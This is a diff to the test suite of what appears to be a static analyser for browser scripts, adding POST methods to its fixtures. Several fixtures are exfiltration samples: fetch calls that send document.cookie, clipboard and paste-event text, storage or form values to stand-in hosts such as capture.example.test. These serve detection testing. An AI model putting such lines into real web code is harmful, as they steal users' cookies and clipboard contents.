@@ -27,7 +27,7 @@ test('a request to the page itself, or of something else, is not data leaving', 
 });
 
 test('network and exfiltration findings distinguish local fetch bindings from the browser API', () => {
-  const payload = '"https://c.example.net/", { body: document.cookie }';
+  const payload = '"https://c.example.net/", { method: "POST", body: document.cookie }';
   for (const source of [
     `function f(fetch) { fetch(${payload}); }`,
     `const fetch = record; fetch(${payload});`,
@@ -50,7 +50,7 @@ test('network and exfiltration findings distinguish local fetch bindings from th
     `'use strict'; { function fetch() {} } fetch(${payload});`,
     `{ async function fetch() {} } fetch(${payload});`,
     `function f(x = fetch(${payload})) { var fetch; }`,
-    `function f(value, ...rest) { var value; fetch("https://c.example.net/", { body: value }); } f(document.cookie);`,
+    `function f(value, ...rest) { var value; fetch("https://c.example.net/", { method: "POST", body: value }); } f(document.cookie);`,
   ]) {
     const { findings } = analyze(source);
     for (const id of ['network-request', 'data-exfiltration']) {
@@ -108,7 +108,7 @@ test('image beacons created with createElement require the browser document', ()
 });
 
 test('data exfiltration distinguishes local document bindings from browser cookies', () => {
-  const send = (receiver) => `fetch("https://c.example.net/", { body: ${receiver}.cookie });`;
+  const send = (receiver) => `fetch("https://c.example.net/", { method: "POST", body: ${receiver}.cookie });`;
   for (const source of [
     `function f(document) { ${send('document')} }`,
     `const document = { cookie: "ready" }; const d = document; ${send('d')}`,
@@ -166,7 +166,7 @@ test('sendBeacon findings require the browser navigator rather than a same-named
 });
 
 test('storage findings distinguish lexical bindings from browser storage', () => {
-  const send = (value) => `fetch("https://metrics.example.test/", { body: ${value} });`;
+  const send = (value) => `fetch("https://metrics.example.test/", { method: "POST", body: ${value} });`;
   for (const source of [
     `const localStorage = { status: 'ready' }; ${send('localStorage.status')}`,
     `function report(localStorage) { ${send('localStorage')} }`,
@@ -195,7 +195,7 @@ test('storage findings distinguish lexical bindings from browser storage', () =>
 });
 
 test('clipboard reads require a browser navigator or a stable clipboard alias', () => {
-  const send = (read) => `${read}.then(value => fetch("https://metrics.example.test/", { body: value }));`;
+  const send = (read) => `${read}.then(value => fetch("https://metrics.example.test/", { method: "POST", body: value }));`;
   for (const source of [
     `const service = { clipboard: { readText() { return 'ready'; } } }; ${send('service.clipboard.readText()')}`,
     `function report(navigator) { ${send('navigator.clipboard.readText()')} }`,
@@ -214,7 +214,7 @@ test('clipboard reads require a browser navigator or a stable clipboard alias', 
     send('window.navigator["clip" + "board"]["read" + "Text"]()'),
     `const host = globalThis; const nav = host.navigator; const board = nav.clipboard; ${send('board.read()')}`,
     `const clipboard = self.navigator.clipboard; ${send('clipboard.readText()')}`,
-    `document.addEventListener('paste', event => fetch('https://metrics.example.test/', { body: event.clipboardData.getData('text/plain') }));`,
+    `document.addEventListener('paste', event => fetch('https://metrics.example.test/', { method: "POST", body: event.clipboardData.getData('text/plain') }));`,
   ]) {
     const { findings } = analyze(source);
     assert.equal(findings.find(({ id }) => id === 'clipboard-access')?.evidence.occurrences.length, 1, source);
@@ -248,7 +248,7 @@ test('writeText requires a browser clipboard receiver for clipboard hijack findi
 });
 
 test('clipboardData reads use the lexical parameter of a clipboard event', () => {
-  const send = (reader) => `fetch("https://metrics.example.test/", { body: ${reader}.getData('text/plain') });`;
+  const send = (reader) => `fetch("https://metrics.example.test/", { method: "POST", body: ${reader}.getData('text/plain') });`;
   for (const source of [
     `const record = { clipboardData: { getData() { return 'ready'; } } }; ${send('record.clipboardData')}`,
     `document.addEventListener('change', event => { ${send('event.clipboardData')} });`,
@@ -318,7 +318,7 @@ test('redirect findings distinguish browser location from local names and proper
 });
 
 test('reading value from a plain record does not imply form capture', () => {
-  const send = (value) => `fetch("https://metrics.example.test/", { body: ${value} });`;
+  const send = (value) => `fetch("https://metrics.example.test/", { method: "POST", body: ${value} });`;
   for (const source of [
     send('({ value: "ready" }).value'),
     `const settings = { value: "ready" }; ${send('settings.value')}`,
@@ -342,7 +342,7 @@ test('reading value from a plain record does not imply form capture', () => {
 });
 
 test('value reads still signal possible form data when record provenance is uncertain', () => {
-  const send = (value) => `fetch("https://metrics.example.test/", { body: ${value} });`;
+  const send = (value) => `fetch("https://metrics.example.test/", { method: "POST", body: ${value} });`;
   const longAliasChain = Array.from({ length: 20 }, (_, i) => `const alias${i} = ${i ? `alias${i - 1}` : 'record'};`).join(' ');
   for (const source of [
     `const field = document.querySelector('input'); ${send('field.value')}`,
@@ -572,10 +572,10 @@ test('a variable of the same name in another function is not taken for the reque
 test('sensitive values stay with their binding across functions and blocks', () => {
   const source = `
     function settings() { const value = document.cookie; return value.length; }
-    function telemetry() { const value = "ready"; fetch("https://metrics.example.test", { body: value }); }
+    function telemetry() { const value = "ready"; fetch("https://metrics.example.test", { method: "POST", body: value }); }
     const value = document.cookie;
-    { const value = "ready"; fetch("https://block.example.test", { body: value }); }
-    function capture() { fetch("https://capture.example.test", { body: value }); }
+    { const value = "ready"; fetch("https://block.example.test", { method: "POST", body: value }); }
+    function capture() { fetch("https://capture.example.test", { method: "POST", body: value }); }
   `;
   const finding = analyze(source).findings.find(({ id }) => id === 'data-exfiltration');
   assert.deepEqual(finding?.evidence.occurrences.map(({ detail }) => detail), ['cookies → https://capture.example.test (fetch)']);
@@ -583,8 +583,8 @@ test('sensitive values stay with their binding across functions and blocks', () 
 
 test('taint reaches the parameter of the resolved call, without reaching a homonym', () => {
   const source = `
-    function post(message) { fetch("https://capture.example.test", { body: message }); }
-    function status(message) { fetch("https://metrics.example.test", { body: message }); }
+    function post(message) { fetch("https://capture.example.test", { method: "POST", body: message }); }
+    function status(message) { fetch("https://metrics.example.test", { method: "POST", body: message }); }
     post(document.cookie);
     status("ready");
   `;
@@ -662,8 +662,8 @@ test('overwriting an argument or parameter breaks the tracked receiver link', ()
 test('a fixed object key does not carry the taint of a variable with that name', () => {
   const source = `
     const message = document.cookie;
-    fetch("https://metrics.example.test", { body: { message: "ready" } });
-    fetch("https://capture.example.test", { body: { message } });
+    fetch("https://metrics.example.test", { method: "POST", body: { message: "ready" } });
+    fetch("https://capture.example.test", { method: "POST", body: { message } });
   `;
   const finding = analyze(source).findings.find(({ id }) => id === 'data-exfiltration');
   assert.deepEqual(finding?.evidence.occurrences.map(({ detail }) => detail), ['cookies → https://capture.example.test (fetch)']);
